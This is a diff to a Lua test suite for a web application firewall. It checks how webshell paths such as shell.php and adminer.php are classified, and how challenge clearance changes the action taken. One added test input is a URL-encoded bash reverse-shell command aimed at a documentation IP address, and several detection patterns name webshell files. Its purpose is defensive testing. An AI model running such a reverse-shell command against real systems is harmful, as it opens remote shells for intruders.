@@ -74,6 +74,15 @@ end
 is({ uri = "/x/shell.php" }, "410", "WAF_WEBSHELL:PATH:shell.php", 410, "block")
 is({ uri = "/adminer.php" }, "410: adminer", "WAF_WEBSHELL:TOOL:adminer.php", 410, "challenge_v2")
 is({ uri = "/gallery/ws.php" }, "410: ws.php", "WAF_WEBSHELL:TOOL:ws.php", 410, "challenge_v2")
+for _, f in ipairs({ "adminer.php", "ws.php" }) do
+  check(waf.is_high_risk_reason("WAF_WEBSHELL:TOOL:" .. f) == false, "410: " .. f .. " opens after the challenge")
+  check(waf.post_clearance_action("challenge_v2", "WAF_WEBSHELL:TOOL:" .. f, "logonly", "block") == "logonly", f .. ", cleared")
+end
+check(waf.is_high_risk_reason("WAF_WEBSHELL:PATH:shell.php") == true, "410: a shell's name does not")
+do -- what else the request carries is what a cleared client is judged by
+  local r, a, id, all = run({ uri = "/adminer.php", args = "c=bash%20-i%20>%26%20/dev/tcp/192.0.2.9/9%200>%261" })
+  check(id == 322 and a == "challenge_v2" and all[410] == "challenge_v2", "410 behind a payload: " .. tostring(r))
+end
 is({ uri = "/x/c99.php" }, "413 is as it was", "WAF_WEBSHELL:PATH:c99.php", 413, "block")
 
 is({ uri = "/x", args = "a=\1\2" }, "601", "WAF_CTRL_CHARS", 601, "block")
@@ -103,8 +112,8 @@ do
   check(id == 439 and a == "challenge_v2", "439: " .. tostring(r) .. " " .. tostring(a))
   check(waf.is_high_risk_reason(r) == false, "439 after clearance: " .. tostring(r))
   check(waf.is_high_risk_reason("WAF_BACKDOOR:DECODE_CHAIN") == true, "the family's others are high-risk still")
-  local _, _, first, all = run({ uri = "/adminer.php", body = XOR })
-  check(first == 410 and all[439] == "challenge_v2", "439 behind a webshell's name: " .. tostring(first))
+  local _, _, first, all = run({ uri = "/x", args = "c=bash%20-i%20>%26%20/dev/tcp/192.0.2.9/9%200>%261", body = XOR })
+  check(first == 322 and all[439] == "challenge_v2", "439 behind a payload: " .. tostring(first))
 end
 
 -- A held block takes no armed one's headline, and with it the ban.
